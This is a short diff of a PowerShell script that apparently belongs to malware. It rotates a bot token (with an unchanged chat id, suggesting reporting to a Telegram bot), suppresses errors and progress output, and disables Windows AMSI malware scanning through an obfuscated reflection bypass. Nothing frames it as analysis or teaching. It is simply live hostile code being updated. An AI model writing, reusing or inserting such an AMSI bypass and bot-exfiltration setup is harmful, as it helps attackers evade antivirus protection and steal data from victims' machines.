@@ -1,4 +1,4 @@
-param($tk='9043164522:AAH4s8wLgYkizDDFdNrYyATArztZeZrA2vQ',$c='8850750237',$JM=20)
+param($tk='9168329703:AAHGI_s-inMnNNnr_1i_3WxdtuDMA5CkfRM',$c='8850750237',$JM=20)
 $ErrorActionPreference=$ProgressPreference='SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol=3072
 try{$a=[Ref].Assembly.GetType('System.Management.Automation.Amsi'+'Utils');$a.GetField('amsi'+'InitFailed','NonPublic,Static').SetValue($null,$true)}catch{}
